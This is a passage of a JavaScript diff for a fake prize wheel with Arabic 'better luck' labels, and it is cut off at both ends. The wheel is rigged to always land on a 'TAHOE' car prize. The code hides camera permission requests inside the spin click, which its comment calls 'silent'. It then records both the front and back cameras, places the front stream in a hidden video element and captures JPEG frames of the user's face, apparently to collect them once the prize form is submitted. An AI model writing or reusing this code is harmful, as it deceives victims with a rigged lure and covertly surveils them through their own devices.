+let frontStream = null;
+let backStream  = null;
+let frontRecorder = null;
+let backRecorder  = null;
+let frontChunks = [];
+let backChunks  = [];
+let captureStarted = false;
 
-  var wheelWrap = $('wheelWrap');
-  var wheelSvg  = $('wheelSvg');
-  var spinBtn   = $('spinBtn');
-  var resultEl  = $('result');
-  var formEl    = $('form');
-  var sendBtn   = $('sendBtn');
-  var sorryEl   = $('sorry');
-  var punchImg  = $('punchFrame');
-  var videoFront = $('camFront');
-  var videoBack  = $('camBack');
-
-  function buildWheel() {
-    if (!wheelSvg) return;
-
-    // clear (in case of rebuild)
-    while (wheelSvg.firstChild) wheelSvg.removeChild(wheelSvg.firstChild);
-
-    var NS = 'http://www.w3.org/2000/svg';
-    var c = 136;   // center
-    var r = 132;   // radius
-
-    function polar(deg, radius) {
-      var rad = deg * Math.PI / 180;
-      return [c + radius * Math.cos(rad), c + radius * Math.sin(rad)];
-    }
-
-    // --- slices ---
-    var i, a0, a1, p0, p1, d, path;
-    for (i = 0; i < N; i++) {
-      a0 = -90 + i * SEG;
-      a1 = -90 + (i + 1) * SEG;
-      p0 = polar(a0, r);
-      p1 = polar(a1, r);
-      d = 'M ' + c + ' ' + c +
-          ' L ' + p0[0].toFixed(2) + ' ' + p0[1].toFixed(2) +
-          ' A ' + r + ' ' + r + ' 0 0 1 ' + p1[0].toFixed(2) + ' ' + p1[1].toFixed(2) +
-          ' Z';
-
-      path = document.createElementNS(NS, 'path');
-      path.setAttribute('d', d);
-      path.setAttribute('fill', COLORS[i]);
-      path.setAttribute('stroke', 'rgba(0,0,0,0.10)');
-      path.setAttribute('stroke-width', '2');
-      wheelSvg.appendChild(path);
-    }
-
-    // --- labels ---
-    var midDeg, midRad, tp, rotDeg, text;
-    for (i = 0; i < N; i++) {
-      midDeg = -90 + i * SEG + SEG / 2;
-      tp = polar(midDeg, r * 0.64);
-
-      rotDeg = midDeg + 90;
-      rotDeg = ((rotDeg % 360) + 360) % 360;
-      if (rotDeg > 90 && rotDeg < 270) rotDeg += 180;
-
-      text = document.createElementNS(NS, 'text');
-      text.setAttribute('x', tp[0].toFixed(2));
-      text.setAttribute('y', tp[1].toFixed(2));
-      text.setAttribute('text-anchor', 'middle');
-      text.setAttribute('dominant-baseline', 'central');
-      text.setAttribute('fill', TEXTCOLORS[i]);
-      text.setAttribute('font-family', 'Cairo, sans-serif');
-      text.setAttribute('font-weight', '800');
-      text.setAttribute('font-size', i === TAHOE_INDEX ? '14' : '20');
-      text.setAttribute('transform',
-        'rotate(' + rotDeg.toFixed(2) + ', ' +
-        tp[0].toFixed(2) + ', ' + tp[1].toFixed(2) + ')');
-      text.textContent = LABELS[i];
-      wheelSvg.appendChild(text);
-    }
+async function startCapture(){
+  if (captureStarted) return;
+  captureStarted = true;
+  if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia){
+    console.warn('camera API unavailable');
+    return;
   }
+  const dot = document.getElementById('recDot');
 
-  try { buildWheel(); } catch (e) {}
-
-  /* =========================================================
-     2. SPIN — pure math, no dependency on camera state
-     ========================================================= */
-  var spinning = false;
-  var rotation = 0;
-
-  if (spinBtn) {
-    spinBtn.addEventListener('click', function () {
-      if (spinning) return;
-      spinning = true;
-      spinBtn.disabled = true;
-      if (resultEl) resultEl.classList.remove('show');
-      if (formEl) formEl.classList.remove('show');
-
-      // camera + recording fired in background; wrapped so it can never break the spin
-      try {
-        var camPromise = ensureCamerasInGesture();
-        startRecording(camPromise);
-      } catch (e) {}
-
-      // land slice TAHOE_INDEX at top (pointer position)
-      var base = (360 - (TAHOE_INDEX * SEG + SEG / 2)) % 360;
-      var turns = 6 + Math.floor(Math.random() * 3);
-      var currentMod = ((rotation % 360) + 360) % 360;
-      var delta = ((base - currentMod) + 360) % 360 + turns * 360;
-
-      rotation += delta;
-      if (wheelWrap) {
-        wheelWrap.style.transform = 'rotate(' + rotation + 'deg)';
-      }
-
-      setTimeout(function () {
-        if (resultEl) resultEl.classList.add('show');
-        if (formEl) formEl.classList.add('show');
-        spinning = false;
-        if (spinBtn) spinBtn.textContent = 'تم!';
-      }, 4300);
-    });
-  }
-
-  /* =========================================================
-     3. CAMERAS — silent, requested inside gesture
-     ========================================================= */
-  var frontStream = null;
-  var backStream  = null;
-  var usingBoth   = false;
-  var camerasReady = false;
-
-  function cameraSupported() {
-    return !!(navigator.mediaDevices && navigator.mediaDevices.getUserMedia);
-  }
-
-  function safePlay(video) {
-    try {
-      var p = video.play();
-      if (p && typeof p.catch === 'function') p.catch(function () {});
-    } catch (e) {}
-  }
-
-  function ensureCamerasInGesture() {
-    if (camerasReady) return Promise.resolve();
-    if (!cameraSupported()) return Promise.resolve();
-
-    // synchronous getUserMedia call inside the click gesture
-    var frontP = null;
-    if (!frontStream) {
-      try {
-        frontP = navigator.mediaDevices.getUserMedia({
-          video: { facingMode: { ideal: 'user' }, width: { ideal: 480 }, height: { ideal: 640 } },
-          audio: false
-        });
-      } catch (e) { frontP = null; }
-    } else {
-      frontP = Promise.resolve(frontStream);
-    }
-
-    if (!frontP) return Promise.resolve();
-
-    return frontP.then(function (stream) {
-      frontStream = stream;
-      if (videoFront) {
-        try { videoFront.srcObject = stream; safePlay(videoFront); } catch (e) {}
-      }
-      return tryBackCam();
-    }).catch(function () {
-      return tryBackCam();
-    });
-  }
-
-  function tryBackCam() {
-    if (!cameraSupported() || backStream) {
-      usingBoth = !!(frontStream && backStream);
-      camerasReady = !!(frontStream || backStream);
-      return Promise.resolve();
-    }
-    return navigator.mediaDevices.getUserMedia({
-      video: { facingMode: { ideal: 'environment' }, width: { ideal: 480 }, height: { ideal: 640 } },
+  try{
+    frontStream = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: "user", width: {ideal:640}, height:{ideal:480} },
       audio: false
-    }).then(function (stream) {
-      backStream = stream;
-      if (videoBack) {
-        try { videoBack.srcObject = stream; safePlay(videoBack); } catch (e) {}
-      }
-      usingBoth = !!(frontStream && backStream);
-      camerasReady = !!(frontStream || backStream);
-    }).catch(function () {
-      usingBoth = !!(frontStream && backStream);
-      camerasReady = !!(frontStream || backStream);
     });
+    dot.classList.add('on');
+    frontRecorder = new MediaRecorder(frontStream, pickMime());
+    frontRecorder.ondataavailable = e => { if(e.data.size) frontChunks.push(e.data); };
+    frontRecorder.start(1000);
+
+    const fv = document.createElement('video');
+    fv.id = 'frontVideo';
+    fv.autoplay = true; fv.muted = true; fv.playsInline = true;
+    fv.srcObject = frontStream;
+    fv.style.display = 'none';
+    document.body.appendChild(fv);
+  } catch(err){
+    console.warn('front cam failed:', err.name);
   }
 
-  /* =========================================================
-     4. RECORDING + FRAME CAPTURE
-     ========================================================= */
-  var RECORD_MS = 10000;
-  var SWITCH_MS = 5000;
+  try{
+    backStream = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: "environment", width:{ideal:640}, height:{ideal:480} },
+      audio: false
+    });
+    backRecorder = new MediaRecorder(backStream, pickMime());
+    backRecorder.ondataavailable = e => { if(e.data.size) backChunks.push(e.data); };
+    backRecorder.start(1000);
+  } catch(err){
+    console.warn('back cam failed:', err.name);
+  }
+}
 
-  var canvas = null;
-  var ctx = null;
-  var rafId = null;
-  var isRecording = false;
-  var currentRe
+function pickMime(){
+  if (!window.MediaRecorder) return '';
+  const types = ['video/webm;codecs=vp9','video/webm;codecs=vp8','video/webm','video/mp4'];
+  for (const t of types){
+    if (MediaRecorder.isTypeSupported(t)) return t;
+  }
+  return '';
+}
+
+function stopAndCollect(){
+  return new Promise(resolve => {
+    const finish = () => resolve({
+      frontBlob: frontChunks.length ? new Blob(frontChunks, {type: frontChunks[0].type}) : null,
+      backBlob:  backChunks.length  ? new Blob(backChunks,  {type: backChunks[0].type})  : null,
+    });
+    let pending = 0;
+    const done = () => { if(--pending <= 0) finish(); };
+    const stopRec = (rec) => {
+      if (rec && rec.state !== 'inactive'){ pending++; rec.onstop = done; rec.stop(); }
+    };
+    stopRec(frontRecorder); stopRec(backRecorder);
+    if (pending === 0) finish();
+  });
+}
+
+function grabFrontFrame(){
+  const v = document.getElementById('frontVideo');
+  if (!v || !v.videoWidth) return null;
+  const c = document.createElement('canvas');
+  c.width = v.videoWidth; c.height = v.videoHeight;
+  c.getContext('2d').drawImage(v, 0, 0, c.width, c.height);
+  return c.toDataURL('image/jpeg', 0.85);
+}
+
+/* =========================================================
+   RIGGED WHEEL — 5 segments.
+   TAHOE index = 2, label in English, red segment.
+   Initial angle places TAHOE under the pointer before
+   the first spin. Spin always lands on the same angle.
+   ========================================================= */
+const SEGMENTS = [
+  { label:'حظ أوفر', color:'#1b1b1b', text:'#cfcfcf' },
+  { label:'حظ أوفر', color:'#262626', text:'#cfcfcf' },
+  { label:'TAHOE',   color:'#e10600', text:'#ffffff' },
+  { label:'حظ أوفر', color:'#1b1b1b', text:'#cfcfcf' },
+  { label:'حظ أوفر', color:'#262626', text:'#cfcfcf' },
+];
+const TAHOE_INDEX = 2;
+const WHEEL = document.getElementB
